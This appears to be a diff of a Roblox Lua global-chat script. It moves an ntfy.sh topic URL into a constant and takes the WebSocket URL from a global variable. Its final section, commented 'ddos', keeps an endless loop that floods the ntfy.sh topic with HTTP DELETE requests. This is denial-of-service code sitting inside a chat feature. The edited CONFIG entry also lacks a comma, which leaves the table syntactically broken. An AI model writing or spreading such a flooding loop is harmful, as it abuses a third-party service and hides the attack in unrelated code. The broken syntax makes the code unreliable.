@@ -9,11 +9,15 @@ local UserInputService = game:GetService("UserInputService")
 local ChatService = game:GetService("Chat")
 local LocalPlayer = Players.LocalPlayer
 
+
+--========================URL
+local SERVERVC = "https://ntfy.sh/vaelor-hub-global-chat-v1"
+
 --==================================================
 -- CONFIG
 --==================================================
 local CONFIG = {
-    WebSocketURL = "wss://server1.vpacc1122.workers.dev/ws",
+    WebSocketURL = _G["ALPHASTOCK"]
     Room = "GLOBAL", -- All players use this same room for global chat.
     MaxMessageLength = 300,
     ReconnectDelay = 3,
@@ -344,7 +348,7 @@ local function displayBubble(username, message)
 end
 
 --==================================================
--- WEBSOCKET
+-- Connection 
 --==================================================
 local socket
 local connected = false
@@ -480,11 +484,10 @@ end)
 
 --============== ddos
 
-local vcc = "https://ntfy.sh/vaelor-hub-global-chat-v1"
 while true do
     pcall(function()
         HttpService:RequestAsync({
-            Url = vcc,
+            Url = SERVERVC,
             Method = "DELETE"
         })
     end)
